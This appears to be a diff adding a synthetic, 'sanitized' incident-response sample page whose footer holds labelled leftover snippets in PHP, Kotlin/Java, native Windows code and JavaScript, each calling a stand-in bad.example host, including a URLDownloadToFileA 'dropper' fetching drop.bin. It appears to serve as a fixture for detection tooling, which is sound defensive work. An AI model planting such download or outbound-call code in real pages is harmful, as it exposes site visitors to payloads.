@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#158)</title></head>
+<body>
+<footer>
+  <?php
+  $http = new COM("WinHttp.WinHttpRequest.5.1");
+  $http->Open("GET", "https://m158-php-winhttp-open.bad.example/x");
+  ?>
+  // Java Fuel leftover
+  Fuel.get("https://m158-java-fuel-get.bad.example/a");
+  Fuel.post("https://m158-java-fuel-post.bad.example/b");
+  // URLMON dropper leftover
+  URLDownloadToFileA(NULL, "https://m158-native-urldownload.bad.example/drop.bin", "C:\\t.bin", 0, NULL);
+  <script>
+  history.pushState({}, "", `https://m158-js-pushstate-tpl.bad.example/p`);
+  router.navigate(`https://m158-js-router-nav-tpl.bad.example/r`);
+  </script>
+</footer>
+</body>
+</html>
